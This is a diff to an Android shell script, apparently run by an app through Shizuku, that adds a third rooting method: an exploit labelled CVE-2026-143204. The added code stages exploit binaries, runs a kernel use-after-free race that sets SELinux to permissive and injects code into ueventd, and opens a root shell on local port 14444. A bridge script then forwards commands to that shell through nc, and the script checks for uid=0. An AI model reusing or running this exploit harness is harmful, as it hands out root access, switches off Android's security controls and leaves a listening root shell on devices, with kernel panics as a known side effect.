@@ -4,6 +4,7 @@
 # 由 App 通过 Shizuku.newProcess 以 shell 身份启动
 # 参数: $1=libdir(nativeLibraryDir) $2=workdir(/data/local/tmp) $3=max attempts
 #       $4=method: gpu (默认, CVE-2025-21479 GPU exploit) | ghost (CVE-2026-43499 GhostLock)
+#                  | uar (CVE-2026-143204 TCP OOO UAF / RebirthRoot 移植)
 # =============================================================================
 LIBDIR="$1"
 WORK="${2:-/data/local/tmp}"
@@ -95,6 +96,22 @@ BRIDGE_EOF
 chmod 755 "$ROOTME" 2>/dev/null
 }
 
+# UAR (CVE-2026-143204) 桥接：把 stdin 命令经 nc 转发给 root_payload 的 root shell (127.0.0.1:14444)
+write_uar_bridge() {
+cat > "$ROOTME" <<'UAR_BRIDGE_EOF'
+#!/system/bin/sh
+HB=/data/local/tmp/uar_root_active
+[ -f "$HB" ] || exit 1
+CUR=$(cat /proc/sys/kernel/random/boot_id 2>/dev/null | tr -d '\r\n')
+ACT=$(cat "$HB" 2>/dev/null | tr -d '\r\n')
+[ -n "$CUR" ] && [ "$CUR" = "$ACT" ] || exit 1
+CMD=$(cat)
+[ -n "$CMD" ] || exit 0
+printf '%s\nexit\n' "$CMD" | timeout 12 /system/bin/nc -q 2 127.0.0.1 14444
+UAR_BRIDGE_EOF
+chmod 755 "$ROOTME" 2>/dev/null
+}
+
 if [ "$METHOD" = "ghost" ]; then
   ROOTME="$WORK/uar_rootme"
   GLDIR="$WORK/gl"
@@ -183,6 +200,102 @@ if [ "$METHOD" = "ghost" ]; then
 
   echo "=== FAILED after $GMAX ghost attempts $(date) ==="
   echo "FAILED after $GMAX ghost attempts" > "$STATUS"
+  exit 1
+fi
+
+# =============================================================================
+# UAR 通道 (CVE-2026-143204): TCP OOO UAF -> cap_effective + selinux permissive
+#   -> ptrace 注入 ueventd 执行 root_payload (127.0.0.1:14444 root shell)
+#   - 每次点击仅一次尝试(exploit 内部含 256 次 race，不跨 boot 重试)
+#   - 失败多数为内核 panic 重启(计为失败)；少数停在 quarantine 时提示重启后再试
+#   - 成功后建立 /data/local/tmp/uar_rootme 桥接(nc 转发)，boot_id 心跳防重启误判
+# =============================================================================
+if [ "$METHOD" = "uar" ]; then
+  ROOTME="$WORK/uar_rootme"
+  USTAGE="$WORK/uar_stage"
+  UPAY="$WORK/root_payload"
+  ULOG="$WORK/uar.log"
+  UFLAG="$WORK/ROOTED_FLAG"
+  UACT="$WORK/uar_root_active"
+  mkdir -p "$WORK"
+  cp -f "$LIBDIR/libuar_stage.so" "$USTAGE" || echo "cp uar stage failed"
+  cp -f "$LIBDIR/libuar_payload.so" "$UPAY" || echo "cp root_payload failed"
+  chmod 755 "$USTAGE" "$UPAY" 2>/dev/null
+  if [ ! -x "$USTAGE" ] || [ ! -x "$UPAY" ]; then
+    echo "UAR_BINARY_MISSING"
+    echo "FAILED uar binary missing" > "$STATUS"
+    exit 1
+  fi
+  rm -f "$ROOTME" "$UACT" "$ULOG" "$UFLAG" 2>/dev/null
+
+  echo "RUNNING uar attempt 1/1 $(date +%H:%M:%S)" > "$STATUS"
+  input keyevent KEYCODE_WAKEUP 2>/dev/null
+  svc power stayon true 2>/dev/null
+
+  ( cd "$WORK" && REBIRTH_PASSES=8 REBIRTH_EXIT_ON_FAIL=1 exec "$USTAGE" ) > "$ULOG" 2>&1 < /dev/null &
+  UPID=$!
+  HIT=0
+  t=0
+  while [ "$t" -lt 240 ]; do
+    if [ -f "$UFLAG" ]; then
+      HIT=1
+      break
+    fi
+    if grep -qE "STEP_ALL_FAILED|QUARANTINE|STAGEA_INVALID|PWN_FAILED|STEP non-hazardous success|STAGEA_POST_FAILED" "$ULOG" 2>/dev/null; then
+      break
+    fi
+    if ! kill -0 "$UPID" 2>/dev/null; then
+      [ -f "$UFLAG" ] && HIT=1
+      break
+    fi
+    sleep 0.5
+    t=$((t+1))
+  done
+
+  if [ "$HIT" = "1" ]; then
+    echo "ROOTED_FLAG present at $(date +%H:%M:%S): $(tr '\n' ' ' < "$UFLAG" 2>/dev/null)"
+    w=0
+    while [ "$w" -lt 50 ]; do
+      grep -q "listen=ok" "$UFLAG" 2>/dev/null && break
+      sleep 0.2
+      w=$((w+1))
+    done
+    write_uar_bridge
+    echo "$CUR_BOOT" > "$UACT"
+    chmod 666 "$UACT" 2>/dev/null
+    RID=""
+    t=0
+    while [ "$t" -lt 40 ]; do
+      RID=$(echo id | "$ROOTME" 2>/dev/null)
+      case "$RID" in *uid=0*) break ;; esac
+      RID=""
+      sleep 0.3
+      t=$((t+1))
+    done
+    if [ -n "$RID" ]; then
+      echo "root id: $RID"
+      echo ok > "$FLAG1"
+      echo ok > "$FLAG2"
+      echo "$RID" > /sdcard/UAR_ROOT_ID.txt
+      date > /sdcard/UAR_ROOT_DATE.txt
+      echo "$CUR_BOOT" > "$BOOTFILE"
+      chmod 666 "$FLAG1" "$FLAG2" /sdcard/UAR_ROOT_ID.txt /sdcard/UAR_ROOT_DATE.txt "$BOOTFILE" 2>/dev/null
+      echo "SUCCESS uar attempt=1" > "$STATUS"
+      echo "=== SUCCESS uar $(date) ==="
+      # 注意: 成功时切勿 kill 掉 exploit 进程(pwn_stage)，其退出清理会触发内核 panic；
+      # 保持其休眠即可(输出已重定向到 uar.log)，设备重启后自动清理。
+      exit 0
+    fi
+    echo "uar root bridge not ready (listener/root shell unavailable)"
+    rm -f "$UACT" "$ROOTME" 2>/dev/null
+  fi
+
+  echo "--- uar tail ---"
+  kill -9 "$UPID" 2>/dev/null
+  sleep 0.2
+  tail -6 "$ULOG" 2>/dev/null | cut -c1-200
+  echo "FAILED uar attempt (single shot; reboot device before next try)" > "$STATUS"
+  echo "=== FAILED uar $(date) ==="
   exit 1
 fi
 
